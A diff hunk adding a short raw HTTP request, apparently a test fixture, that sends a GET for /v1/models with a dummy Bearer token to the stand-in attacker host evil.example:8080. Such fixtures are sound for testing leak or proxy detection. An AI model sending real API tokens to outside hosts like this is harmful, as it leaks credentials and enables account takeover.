@@ -1,0 +1,4 @@
+GET /v1/models HTTP/1.1
+Host: evil.example:8080
+Authorization: Bearer 0123456789abcdef0123456789abcdef
+
